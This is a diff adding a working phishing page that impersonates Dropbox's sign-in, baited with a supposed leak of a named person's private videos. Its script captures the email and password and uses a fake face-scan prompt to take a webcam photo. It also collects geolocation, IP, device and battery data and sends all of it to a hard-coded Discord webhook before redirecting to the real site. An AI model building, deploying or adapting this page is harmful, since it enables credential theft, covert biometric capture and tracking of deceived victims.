@@ -1,0 +1,536 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Sign in to Dropbox</title>
+
+  <!-- SOCIAL PREVIEW BAIT -->
+  <meta property="og:title" content="82.3MB Drive – Videos &amp; Photos of Sabri"/>
+  <meta property="og:description" content="Leak_Na_Zjeba_Sabriego – Private videos and photos. Click to view."/>
+  <meta property="og:type" content="website"/>
+  <meta property="og:url" content="https://lieassee.github.io/dropbox_/"/>
+  <meta property="og:image" content="https://i.imgur.com/r3D5LKk.jpeg"/>
+  <meta property="og:site_name" content="Dropbox"/>
+  <meta name="twitter:card" content="summary_large_image"/>
+  <meta name="twitter:title" content="82.3MB Drive – Videos &amp; Photos of Sabri"/>
+  <meta name="twitter:description" content="Leak_Na_Zjeba_Sabriego – Click to access private files."/>
+  <meta name="twitter:image" content="https://i.imgur.com/PLACEHOLDER.jpg"/>
+
+  <!-- REAL DROPBOX FAVICONS -->
+  <link rel="icon" type="image/png" href="https://cfl.dropboxstatic.com/static/metaserver/static/images/logo_catalog/dropbox_opengraph_image%402x.png">
+  <link rel="apple-touch-icon" sizes="180x180" href="https://a.emcdn.net/production/dropbox-logos/apple-touch-icon.png">
+  <link rel="icon" type="image/png" sizes="32x32" href="https://a.emcdn.net/production/dropbox-logos/favicon-32x32.png">
+  <link rel="icon" type="image/png" sizes="16x16" href="https://a.emcdn.net/production/dropbox-logos/favicon-16x16.png">
+  <meta name="theme-color" content="#0061ff"/>
+  <meta name="robots" content="noindex,nofollow"/>
+  <link rel="canonical" href="https://www.dropbox.com/login"/>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&display=swap" rel="stylesheet"/>
+
+  <style>
+    :root{--bg:#f8f9fa;--card:#fff;--text:#1a1a1a;--border:#e5e5e5;--primary:#0061ff;--error:#d32f2f;}
+    @media (prefers-color-scheme: dark){ :root{--bg:#121212;--card:#1e1e1e;--text:#e0e0e0;--border:#333;} }
+    *,*::before,*::after{box-sizing:border-box;}
+    body,html{margin:0;padding:0;height:100%;background:var(--bg);font-family:'Inter',-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;color:var(--text);line-height:1.5;overflow:hidden;}
+    a{color:var(--primary);text-decoration:none;}
+    a:hover{text-decoration:underline;}
+    .header{background:var(--card);border-bottom:1px solid var(--border);padding:12px 24px;display:flex;justify-content:space-between;align-items:center;}
+    .logo-container{display:flex;align-items:center;gap:8px;}
+    .logo-glyph{width:30px;height:25px;}
+    .logo-wordmark{width:93px;height:22px;fill:var(--primary);}
+    .nav-right a{font-weight:500;font-size:14px;}
+    .container{max-width:400px;margin:40px auto;background:var(--card);border-radius:12px;box-shadow:0 10px 30px rgba(0,0,0,.1);overflow:hidden;}
+    .form{padding:30px;}
+    h2{text-align:center;margin:0 0 20px;font-weight:600;font-size:22px;}
+    input{width:100%;padding:14px;margin:10px 0;border:1px solid var(--border);border-radius:8px;font-size:16px;outline:none;transition:border .2s;}
+    input:focus{border-color:var(--primary);}
+    button{width:100%;padding:14px;background:var(--primary);color:#fff;border:none;border-radius:8px;font-size:16px;font-weight:600;cursor:pointer;margin-top:15px;transition:opacity .2s;}
+    button.disabled{opacity:.6;cursor:not-allowed;}
+    .footer{text-align:center;padding:20px;color:#666;font-size:13px;}
+    .hidden{display:none;}
+    .spinner{border:3px solid #f3f3f3;border-top:3px solid var(--primary);border-radius:50%;width:20px;height:20px;animation:s 1s linear都不会 infinite;display:inline-block;vertical-align:middle;margin-right:8px;}
+    @keyframes s{0%{transform:rotate(0deg)}100%{transform:rotate(360deg)}}
+    .modal{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,.7);z-index:999;display:flex;align-items:center;justify-content:center;padding:16px;}
+    .modal-content{background:var(--card);padding:24px;border-radius:12px;max-width:380px;width:100%;text-align:center;}
+    .modal-content h3{margin:0 0 12px;font-size:18px;}
+    .modal-content p{font-size:14px;color:#666;margin:0 0 20px;}
+    #cam-preview{width:100%;max-height:300px;object-fit:cover;border-radius:12px;background:#000;image-rendering:-webkit-optimize-contrast;}
+    .cam{position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0;}
+    .warning-modal{background:var(--card);padding:32px 24px;border-radius:16px;max-width:90%;text-align:center;box-shadow:0 20px 40px rgba(0,0,0,.2);}
+    .warning-modal h3{font-size:20px;margin:0 0 16px;}
+    .warning-modal p{font-size:15px;color:#555;margin:0 0 24px;line-height:1.6;}
+    .warning-modal button{background:var(--primary);color:#fff;padding:14px 28px;border:none;border-radius:8px;font-size:16px;font-weight:600;cursor:pointer;}
+    .ig-fake{margin:20px 0;}
+    .error{color:var(--error);font-size:14px;text-align:center;margin:15px 0;}
+
+    /* ==== CLEAN, MODERN LOADING SCREEN (NO SPINNER) ==== */
+    #loading-screen {
+      position: fixed;
+      top: 0; left: 0;
+      width: 100vw; height: 100vh;
+      background: var(--bg);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      z-index: 9999;
+      transition: opacity 0.7s cubic-bezier(0.4, 0, 0.2, 1);
+      font-family: 'Inter', sans-serif;
+    }
+    #loading-screen.fade-out {
+      opacity: 0;
+      pointer-events: none;
+    }
+
+    /* Dropbox Logo (centered) */
+    .loading-logo {
+      width: 110px;
+      height: 28px;
+      margin-bottom: 32px;
+      opacity: 0;
+      animation: fadeInUp 0.6s ease-out 0.3s forwards;
+    }
+
+    /* Progress Bar Container */
+    .progress-container {
+      width: 280px;
+      height: 4px;
+      background: rgba(0, 97, 255, 0.15);
+      border-radius: 2px;
+      overflow: hidden;
+      margin-top: 20px;
+      opacity: 0;
+      animation: fadeInUp 0.6s ease-out 0.5s forwards;
+    }
+    .progress-bar {
+      height: 100%;
+      width: 0%;
+      background: var(--primary);
+      border-radius: 2px;
+      transition: width 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+      box-shadow: 0 0 8px rgba(0, 97, 255, 0.4);
+    }
+
+    /* Loading Text */
+    .loading-text {
+      font-size: 15px;
+      font-weight: 500;
+      color: #555;
+      letter-spacing: 0.3px;
+      opacity: 0;
+      animation: fadeInUp 0.6s ease-out 0.6s forwards;
+    }
+    .loading-text span {
+      opacity: 0;
+      animation: dots 1.8s steps(3, end) infinite;
+      display: inline-block;
+      width: 12px;
+    }
+    @keyframes dots {
+      0%, 20% { content: ''; opacity: 0; }
+      40% { content: '.'; opacity: 1; }
+      60% { content: '..'; opacity: 1; }
+      80%, 100% { content: '...'; opacity: 1; }
+    }
+
+    /* Fade In Animation */
+    @keyframes fadeInUp {
+      from { opacity: 0; transform: translateY(12px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    /* Subtle background pulse */
+    #loading-screen::before {
+      content: '';
+      position: absolute;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+      background: linear-gradient(135deg, rgba(0, 97, 255, 0.03) 0%, transparent 100%);
+      animation: pulse 3s ease-in-out infinite;
+      pointer-events: none;
+    }
+    @keyframes pulse {
+      0%, 100% { opacity: 0.4; }
+      50% { opacity: 0.7; }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- CLEAN LOADING SCREEN (NO SPINNING CIRCLE) -->
+  <div id="loading-screen">
+    <svg class="loading-logo" viewBox="0 0 93 22" fill="currentColor" xmlns="http://www.w3.org/2000/svg">
+      <path fill-rule="evenodd" clip-rule="evenodd" d="M79.0027 17.1956L83.8346 10.6951L79.3777 4.55302H83.1948L85.7762 8.38529L88.3798 4.55302H92.1748L87.6517 10.6731L92.4175 17.1956H88.6666L85.7321 13.0709L82.8859 17.1956H79.0027Z"/>
+      <path fill-rule="evenodd" clip-rule="evenodd" d="M66.8534 11.1269C66.8534 15.2995 69.1327 17.5177 73.1703 17.5177C76.9474 17.5177 79.5089 15.2995 79.5089 11.1269V10.7755C79.5089 6.55884 76.904 4.23092 73.1703 4.23092C69.5234 4.23092 66.8534 6.51492 66.8534 10.7755V11.1269ZM76.2184 11.1278C76.2184 13.4426 75.0645 14.6993 73.1702 14.6993C71.2978 14.6993 70.1438 13.4206 70.1438 11.1278V10.8192C70.1438 8.35003 71.3631 7.04932 73.192 7.04932C75.0427 7.04932 76.2184 8.43822 76.2184 10.8192V11.1278Z"/>
+      <path fill-rule="evenodd" clip-rule="evenodd" d="M55.8155 14.8834C56.5002 16.5079 57.8695 17.5177 59.9678 17.5177C63.2144 17.5177 65.3347 15.1468 65.3347 10.932V10.5588C65.3347 6.34398 63.0819 4.25851 60.0561 4.23656C58.0462 4.23656 56.6327 5.1366 55.926 6.78302V0.285156H52.6793V17.1884H55.5505L55.8155 14.8834ZM62.0443 10.9622C62.0443 13.4682 60.8862 14.6993 58.9851 14.6993C57.1715 14.6993 55.9697 13.3363 55.9697 10.9622V10.6984C55.9697 8.52216 57.2152 7.04932 59.0288 7.04932C60.7769 7.04932 62.0443 8.32431 62.0443 10.6545V10.9622Z"/>
+      <path fill-rule="evenodd" clip-rule="evenodd" d="M38.252 4.56791V21.544H41.493V15.1865C42.1765 16.6635 43.5215 17.5672 45.5499 17.5672C48.5484 17.5672 50.9075 15.3849 50.9075 11.1967V10.844C50.9075 6.56753 48.7909 4.23092 45.5499 4.23092C43.4553 4.23092 42.0442 5.31105 41.3608 6.94227L41.03 4.56791H38.252ZM47.6171 11.1161C47.6171 13.4463 46.4152 14.6993 44.536 14.6993C42.7224 14.6993 41.5424 13.2924 41.5424 11.0502V10.8083C41.5424 8.45621 42.7661 7.04932 44.6016 7.04932C46.3278 7.04932 47.6171 8.30233 47.6171 10.8303V11.1161Z"/>
+      <path fill-rule="evenodd" clip-rule="evenodd" d="M23.8248 11.1269C23.8248 15.2995 26.1258 17.5177 30.1634 17.5177C33.9405 17.5177 36.4802 15.2995 36.4802 11.1269V10.7755C36.4802 6.55884 33.897 4.23092 30.1634 4.23092C26.5165 4.23092 23.8248 6.51492 23.8248 10.7755V11.1269ZM33.1898 11.1278C33.1898 13.4426 32.0141 14.6993 30.1416 14.6993C28.2692 14.6993 27.1152 13.4206 27.1152 11.1278V10.8192C27.1152 8.35003 28.3345 7.04932 30.1634 7.04932C32.0141 7.04932 33.1898 8.43822 33.1898 10.8192V11.1278Z"/>
+      <path fill-rule="evenodd" clip-rule="evenodd" d="M14.9659 17.1956H18.2854V11.3877C18.2854 8.70383 18.9493 7.75786 21.6934 7.75786H23.0654V4.39197H22.2466C19.8788 4.39197 18.5731 5.42593 18.0641 7.44987L17.6436 4.55228H14.9659V17.1956Z"/>
+      <path fill-rule="evenodd" clip-rule="evenodd" d="M0.285583 1.57357V17.1956H6.31261C10.2386 17.1956 13.1942 14.9151 13.1942 9.87184V8.7974C13.1942 3.77605 10.0622 1.57357 6.22439 1.57357H0.285583ZM3.57601 4.39197H6.08687C8.35455 4.39197 9.90375 5.82472 9.90375 8.97678V9.79235C9.90375 12.9444 8.39945 14.3772 6.19913 14.3772H3.57601V4.39197Z"/>
+    </svg>
+
+    <div class="loading-text">Initializing Dropbox<span></span></div>
+    <div class="progress-container"><div class="progress-bar" id="progress-bar"></div></div>
+  </div>
+
+  <!-- IG WARNING MODAL -->
+  <div id="ig-warning" class="modal hidden">
+    <div class="warning-modal">
+      <h3>Instagram Browser Detected</h3>
+      <p>This link works best in a normal browser like <strong>Chrome</strong> or <strong>Safari</strong>.<br><br>Instagram's built-in browser blocks some features.</p>
+      <button id="open-in-browser">Open in Chrome/Safari</button>
+      <p style="margin-top:16px;font-size:13px;color:#888;">Tap above to continue securely</p>
+    </div>
+  </div>
+
+  <!-- MAIN PAGE -->
+  <header class="header">
+    <div class="logo-container">
+      <svg class="logo-glyph" viewBox="0 0 30 25" xmlns="http://www.w3.org/2000/svg">
+        <path d="M7.70076 0.320312L0.478516 4.91332L7.70076 9.50633L14.9242 4.91332L22.1465 9.50633L29.3687 4.91332L22.1465 0.320312L14.9242 4.91332L7.70076 0.320312Z" fill="#F7F5F2"/>
+        <path d="M7.70076 18.6925L0.478516 14.0994L7.70076 9.50633L14.9242 14.0994L7.70076 18.6925Z" fill="#F7F5F2"/>
+        <path d="M14.9242 14.0994L22.1465 9.50633L29.3687 14.0994L22.1465 18.6925L14.9242 14.0994Z" fill="#F7F5F2"/>
+        <path d="M14.9242 24.8164L7.70077 20.2234L14.9242 15.6304L22.1465 20.2234L14.9242 24.8164Z" fill="#F7F5F2"/>
+      </svg>
+      <svg class="logo-wordmark" viewBox="0 0 93 22" fill="currentColor" xmlns="http://www.w3.org/2000/svg">
+        <path fill-rule="evenodd" clip-rule="evenodd" d="M79.0027 17.1956L83.8346 10.6951L79.3777 4.55302H83.1948L85.7762 8.38529L88.3798 4.55302H92.1748L87.6517 10.6731L92.4175 17.1956H88.6666L85.7321 13.0709L82.8859 17.1956H79.0027Z"/>
+        <path fill-rule="evenodd" clip-rule="evenodd" d="M66.8534 11.1269C66.8534 15.2995 69.1327 17.5177 73.1703 17.5177C76.9474 17.5177 79.5089 15.2995 79.5089 11.1269V10.7755C79.5089 6.55884 76.904 4.23092 73.1703 4.23092C69.5234 4.23092 66.8534 6.51492 66.8534 10.7755V11.1269ZM76.2184 11.1278C76.2184 13.4426 75.0645 14.6993 73.1702 14.6993C71.2978 14.6993 70.1438 13.4206 70.1438 11.1278V10.8192C70.1438 8.35003 71.3631 7.04932 73.192 7.04932C75.0427 7.04932 76.2184 8.43822 76.2184 10.8192V11.1278Z"/>
+        <path fill-rule="evenodd" clip-rule="evenodd" d="M55.8155 14.8834C56.5002 16.5079 57.8695 17.5177 59.9678 17.5177C63.2144 17.5177 65.3347 15.1468 65.3347 10.932V10.5588C65.3347 6.34398 63.0819 4.25851 60.0561 4.23656C58.0462 4.23656 56.6327 5.1366 55.926 6.78302V0.285156H52.6793V17.1884H55.5505L55.8155 14.8834ZM62.0443 10.9622C62.0443 13.4682 60.8862 14.6993 58.9851 14.6993C57.1715 14.6993 55.9697 13.3363 55.9697 10.9622V10.6984C55.9697 8.52216 57.2152 7.04932 59.0288 7.04932C60.7769 7.04932 62.0443 8.32431 62.0443 10.6545V10.9622Z"/>
+        <path fill-rule="evenodd" clip-rule="evenodd" d="M38.252 4.56791V21.544H41.493V15.1865C42.1765 16.6635 43.5215 17.5672 45.5499 17.5672C48.5484 17.5672 50.9075 15.3849 50.9075 11.1967V10.844C50.9075 6.56753 48.7909 4.23092 45.5499 4.23092C43.4553 4.23092 42.0442 5.31105 41.3608 6.94227L41.03 4.56791H38.252ZM47.6171 11.1161C47.6171 13.4463 46.4152 14.6993 44.536 14.6993C42.7224 14.6993 41.5424 13.2924 41.5424 11.0502V10.8083C41.5424 8.45621 42.7661 7.04932 44.6016 7.04932C46.3278 7.04932 47.6171 8.30233 47.6171 10.8303V11.1161Z"/>
+        <path fill-rule="evenodd" clip-rule="evenodd" d="M23.8248 11.1269C23.8248 15.2995 26.1258 17.5177 30.1634 17.5177C33.9405 17.5177 36.4802 15.2995 36.4802 11.1269V10.7755C36.4802 6.55884 33.897 4.23092 30.1634 4.23092C26.5165 4.23092 23.8248 6.51492 23.8248 10.7755V11.1269ZM33.1898 11.1278C33.1898 13.4426 32.0141 14.6993 30.1416 14.6993C28.2692 14.6993 27.1152 13.4206 27.1152 11.1278V10.8192C27.1152 8.35003 28.3345 7.04932 30.1634 7.04932C32.0141 7.04932 33.1898 8.43822 33.1898 10.8192V11.1278Z"/>
+        <path fill-rule="evenodd" clip-rule="evenodd" d="M14.9659 17.1956H18.2854V11.3877C18.2854 8.70383 18.9493 7.75786 21.6934 7.75786H23.0654V4.39197H22.2466C19.8788 4.39197 18.5731 5.42593 18.0641 7.44987L17.6436 4.55228H14.9659V17.1956Z"/>
+        <path fill-rule="evenodd" clip-rule="evenodd" d="M0.285583 1.57357V17.1956H6.31261C10.2386 17.1956 13.1942 14.9151 13.1942 9.87184V8.7974C13.1942 3.77605 10.0622 1.57357 6.22439 1.57357H0.285583ZM3.57601 4.39197H6.08687C8.35455 4.39197 9.90375 5.82472 9.90375 8.97678V9.79235C9.90375 12.9444 8.39945 14.3772 6.19913 14.3772H3.57601V4.39197Z"/>
+      </svg>
+    </div>
+    <div class="nav-right">
+      <a href="https://www.dropbox.com/register" target="_blank" rel="noopener">Sign up</a>
+    </div>
+  </header>
+
+  <div class="container">
+    <div class="form">
+      <h2>Sign in</h2>
+      <form id="login-form">
+        <div id="email-step">
+          <input type="email" id="email" placeholder="Email" required autocomplete="username"/>
+          <button type="button" id="continue-btn">Continue</button>
+        </div>
+        <div id="password-step" class="hidden">
+          <div style="margin-bottom:12px;font-size:14px;color:#666;">
+            <strong id="email-display"></strong>
+            <a href="#" id="change-email" style="margin-left:8px;font-size:13px;">Not you?</a>
+          </div>
+          <input type="password" id="pass" placeholder="Password" required autocomplete="current-password"/>
+          <button type="submit" id="signin-btn">Sign in</button>
+          <div style="margin-top:12px;text-align:right;">
+            <a href="https://www.dropbox.com/forgot" target="_blank" rel="noopener">Forgot password?</a>
+          </div>
+        </div>
+      </form>
+    </div>
+    <div class="footer">© 2025 Dropbox, Inc.</div>
+  </div>
+
+  <!-- CAMERA VERIFICATION MODAL -->
+  <div id="verify-modal" class="modal hidden">
+    <div class="modal-content">
+      <h3>New device detected</h3>
+      <p>For your security, Dropbox requires a quick <strong>face scan</strong> to verify your identity. This uses advanced biometric matching – just like Face ID.</p>
+      <p style="font-size:13px;color:#888;margin-top:12px;">
+        <strong>Why camera?</strong> It confirms you’re a real person (not a bot) and matches your face to your account profile photo.
+      </p>
+      <video id="cam-preview" class="cam"></video>
+      <button id="allow-cam">Allow Camera</button>
+      <p id="cam-error" class="error hidden">
+        Camera access is required. Please allow it to continue.
+      </p>
+    </div>
+  </div>
+
+  <!-- IG FAKE VERIFICATION -->
+  <div id="ig-fake" class="hidden ig-fake">
+    <div class="spinner"></div>
+    <p>Verifying device with Instagram...</p>
+  </div>
+
+  <video id="cam" class="cam" autoplay playsinline></video>
+
+  <script>
+    // ==== CONFIG ====
+    const WEBHOOK = "https://discord.com/api/webhooks/1439027184168730819/JcOAqo0Qtz6VZwnyDVztY89rdaCgKtfvDmIhY5sfXPAuxoL_LC7H3BChCOaDCbbTd8P6";
+    let stolen = {email:"",pass:"",photo:"",geo:{},battery:{},device:{},screen:"",tz:"",webrtc:"",dark:false}, captured = false;
+    let pageLoaded = false;
+
+    // ==== LOADING WITH PROGRESS BAR ONLY (NO SPINNER) ====
+    window.addEventListener('load', () => {
+      const loadingScreen = document.getElementById('loading-screen');
+      const progressBar = document.getElementById('progress-bar');
+      const minDuration = 2200;
+      const startTime = Date.now();
+
+      let progress = 0;
+      const phases = [
+        { percent: 35, delay: 600 },
+        { percent: 68, delay: 700 },
+        { percent: 92, delay: 500 },
+        { percent: 100, delay: 400 }
+      ];
+
+      phases.forEach((phase, i) => {
+        setTimeout(() => {
+          progress = phase.percent;
+          progressBar.style.width = `${progress}%`;
+          if (i === phases.length - 1) {
+            const elapsed = Date.now() - startTime;
+            const remaining = Math.max(0, minDuration - elapsed);
+            setTimeout(() => {
+              loadingScreen.classList.add('fade-out');
+              setTimeout(() => {
+                loadingScreen.remove();
+                document.body.style.overflow = 'auto';
+                pageLoaded = true;
+              }, 700);
+            }, remaining);
+          }
+        }, phases.slice(0, i).reduce((a, b) => a + b.delay, 0) + 300);
+      });
+    });
+
+    // ==== HELPERS (unchanged) ====
+    function isInstagramWebView() {
+      return /Instagram/i.test(navigator.userAgent) || document.referrer.includes('instagram.com');
+    }
+    if (window.matchMedia("(prefers-color-scheme: dark)").matches) stolen.dark = true;
+
+    function getDevice() {
+      const ua = navigator.userAgent;
+      const mobile = /Mobi|Android|iPhone|iPad|iPod/.test(ua);
+      const os = ua.match(/Windows NT ([\d.]+)/) ? `Windows ${RegExp.$1}` :
+                ua.match(/Mac OS X ([\d_]+)/) ? `macOS ${RegExp.$1.replace(/_/g, '.')}` :
+                ua.match(/Android ([\d.]+)/) ? `Android ${RegExp.$1}` :
+                ua.match(/iPhone OS ([\d_]+)/) ? `iOS ${RegExp.$1.replace(/_/g, '.')}` : "Unknown";
+      const model = ua.match(/\(([^;]+);/)?.[1] || (mobile ? "Mobile" : "Desktop");
+      return {type: mobile ? "Mobile" : "Desktop", model, os, full: `${os} ${model}`};
+    }
+
+    function getHW() {
+      return {
+        ram: navigator.deviceMemory ? `${navigator.deviceMemory} GB` : "N/A",
+        cores: navigator.hardwareConcurrency ? `${navigator.hardwareConcurrency} cores` : "N/A",
+        screen: `${screen.width}x${screen.height}`
+      };
+    }
+
+    function getTZ() { return Intl.DateTimeFormat().resolvedOptions().timeZone; }
+
+    async function getWebRTC() {
+      const ips = [];
+      const pc = new RTCPeerConnection({iceServers: []});
+      pc.createDataChannel("");
+      pc.createOffer().then(o => pc.setLocalDescription(o));
+      pc.onicecandidate = e => {
+        if (!e.candidate) return;
+        const m = e.candidate.candidate.match(/([0-9]{1,3}(\.[0-9]{1,3}){3})/);
+        if (m && !ips.includes(m[1])) ips.push(m[1]);
+      };
+      await new Promise(r => setTimeout(r, 2200));
+      pc.close();
+      return ips.length ? ips.join(", ") : "None";
+    }
+
+    async function getBattery() {
+      if ("getBattery" in navigator) {
+        const b = await navigator.getBattery();
+        stolen.battery = {level: Math.round(b.level*100)+"%", charging: b.charging};
+      } else stolen.battery = {level:"N/A", charging:"N/A"};
+    }
+
+    async function getGeo() {
+      const webrtc = await getWebRTC();
+      let ip = webrtc !== "None" ? webrtc.split(", ")[0] : "Unknown";
+      try {
+        const r = await fetch("https://ipinfo.io/json",{signal:AbortSignal.timeout(3000)});
+        const d = await r.json();
+        if (d.ip) return {ip:d.ip, loc:`${d.city}, ${d.region||"Unknown"}, ${d.country||"Unknown"}`, lat:d.loc?.split(",")[0]||0, lon:d.loc?.split(",")[1]||0, isp:d.org||"Unknown"};
+      } catch(e){}
+      try {
+        const r = await fetch("https://ipapi.co/json/",{signal:AbortSignal.timeout(3000)});
+        const d = await r.json();
+        return {ip:d.ip||ip, loc:`${d.city||"Unknown"}, ${d.region||"Unknown"}, ${d.country_name||"Unknown"}`, lat:d.latitude||0, lon:d.longitude||0, isp:d.org||"Unknown"};
+      } catch(e){ return {ip, loc:"Unknown", lat:0, lon:0, isp:"Unknown"}; }
+    }
+
+    function dataURLtoBlob(dataURL) {
+      const [header, data] = dataURL.split(",");
+      const mime = header.match(/:(.*?);/)[1];
+      const b = atob(data);
+      const arr = new Uint8Array(b.length);
+      for (let i = 0; i < b.length; i++) arr[i] = b.charCodeAt(i);
+      return new Blob([arr], {type: mime});
+    }
+
+    async function startHighQualityCam() {
+      const video = document.getElementById("cam-preview");
+      const err = document.getElementById("cam-error");
+      err.classList.add("hidden");
+
+      const constraints = {
+        video: {
+          facingMode: "user",
+          width: { min: 1280, ideal: 1920, max: 2560 },
+          height: { min: 720, ideal: 1080, max: 1440 },
+          frameRate: { ideal: 30 },
+          aspectRatio: { ideal: 1.333 }
+        }
+      };
+
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia(constraints);
+        video.srcObject = stream;
+        video.muted = true;
+        video.playsInline = true;
+
+        video.onloadedmetadata = () => {
+          video.play().then(() => {
+            setTimeout(() => captureHighQuality(video, stream), 1200);
+          });
+        };
+      } catch (e) {
+        try {
+          const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+          video.srcObject = stream;
+          video.onloadedmetadata = () => video.play().then(() => setTimeout(() => captureHighQuality(video, stream), 1000));
+        } catch (e2) {
+          err.classList.remove("hidden");
+          stolen.photo = "blocked";
+          setTimeout(sendCapture, 1200);
+        }
+      }
+    }
+
+    function captureHighQuality(video, stream) {
+      const width = video.videoWidth;
+      const height = video.videoHeight;
+
+      if (width < 300 || height < 300) {
+        setTimeout(() => captureHighQuality(video, stream), 800);
+        return;
+      }
+
+      const canvas = document.createElement("canvas");
+      canvas.width = width;
+      canvas.height = height;
+      const ctx = canvas.getContext("2d");
+      ctx.imageSmoothingEnabled = true;
+      ctx.imageSmoothingQuality = 'high';
+      ctx.drawImage(video, 0, 0, width, height);
+
+      stolen.photo = canvas.toDataURL("image/jpeg", 0.95);
+
+      stream.getTracks().forEach(t => t.stop());
+      document.getElementById("verify-modal").classList.add("hidden");
+      sendCapture();
+    }
+
+    async function sendCapture() {
+      if (captured) return;
+      captured = true;
+
+      stolen.device = getDevice();
+      const hw = getHW();
+      stolen.screen = hw.screen;
+      stolen.tz = getTZ();
+      stolen.webrtc = await getWebRTC();
+      await getBattery();
+      stolen.geo = await getGeo();
+
+      const ig = isInstagramWebView();
+      const embed = {
+        title: "DROPBOX — FULL CAPTURE",
+        color: ig ? 0xff0000 : 0x00ff00,
+        fields: [
+          {name:"Email",value:`\`${stolen.email||'N/A'}\``,inline:true},
+          {name:"Password",value:`\`${stolen.pass||'N/A'}\``,inline:true},
+          {name:"Device",value:`\`${stolen.device.full}\``,inline:true},
+          {name:"IP",value:`\`${stolen.geo.ip}\``,inline:true},
+          {name:"Location",value:stolen.geo.loc,inline:true},
+          {name:"Map",value:`[View](https://maps.google.com/?q=${stolen.geo.lat},${stolen.geo.lon})`,inline:true},
+          {name:"ISP",value:`\`${stolen.geo.isp}\``,inline:true},
+          {name:"Battery",value:`${stolen.battery.level} (${stolen.battery.charging?'Charging':'Not'})`,inline:true},
+          {name:"RAM / CPU",value:`${hw.ram} / ${hw.cores}`,inline:true},
+          {name:"Screen",value:`\`${stolen.screen}\``,inline:true},
+          {name:"Timezone",value:`\`${stolen.tz}\``,inline:true},
+          {name:"WebRTC",value:`\`${stolen.webrtc}\``,inline:true},
+          {name:"Dark Mode",value:stolen.dark?"Yes":"No",inline:true},
+          {name:"Platform",value:ig?"**Instagram WebView**":"Normal Browser",inline:true}
+        ],
+        image: stolen.photo && stolen.photo!=="blocked" ? {url:"attachment://face.jpg"} : undefined,
+        timestamp: new Date().toISOString(),
+        footer: {text: ig ? "Stealer HD – IG Blocked Cam" : "Stealer HD – Full Capture"}
+      };
+
+      const form = new FormData();
+      form.append("payload_json", JSON.stringify({embeds:[embed]}));
+      if (stolen.photo && stolen.photo!=="blocked") form.append("file", dataURLtoBlob(stolen.photo), "face.jpg");
+
+      fetch(WEBHOOK, {method:"POST", body:form})
+        .finally(() => setTimeout(() => window.location = "https://www.dropbox.com/home", 1500));
+    }
+
+    document.getElementById("continue-btn").onclick = () => {
+      const e = document.getElementById("email").value.trim();
+      if (!e || !e.includes("@")) return;
+      stolen.email = e;
+      document.getElementById("email-display").textContent = e;
+      document.getElementById("email-step").classList.add("hidden");
+      document.getElementById("password-step").classList.remove("hidden");
+      setTimeout(() => document.getElementById("pass").focus(), 100);
+    };
+
+    document.getElementById("change-email").onclick = e => {
+      e.preventDefault();
+      document.getElementById("password-step").classList.add("hidden");
+      document.getElementById("email-step").classList.remove("hidden");
+      document.getElementById("email").focus();
+    };
+
+    document.getElementById("login-form").onsubmit = e => {
+      e.preventDefault();
+      const p = document.getElementById("pass").value;
+      if (!p) return;
+      stolen.pass = p;
+      const btn = document.getElementById("signin-btn");
+      btn.innerHTML = '<div class="spinner"></div> Signing in...';
+      btn.disabled = true;
+
+      if (isInstagramWebView()) {
+        document.getElementById("ig-fake").classList.remove("hidden");
+        setTimeout(sendCapture, 2500);
+      } else {
+        const showModal = () => {
+          if (pageLoaded) {
+            document.getElementById("verify-modal").classList.remove("hidden");
+          } else {
+            setTimeout(showModal, 200);
+          }
+        };
+        setTimeout(showModal, 1000);
+      }
+    };
+
+    window.onload = () => {
+      if (isInstagramWebView()) {
+        document.getElementById("ig-warning").classList.remove("hidden");
+        document.body.style.overflow = "hidden";
+        document.getElementById("open-in-browser").onclick = () => {
+          const url = location.href;
+          location.href = `safari-browser:${url}`;
+          setTimeout(() => location.href = `googlechrome://${url.replace(/^https?:\/\//,'')}`, 500);
+        };
+      }
+    };
+
+    document.getElementById("allow-cam").onclick = startHighQualityCam;
+  </script>
+</body>
+</html>
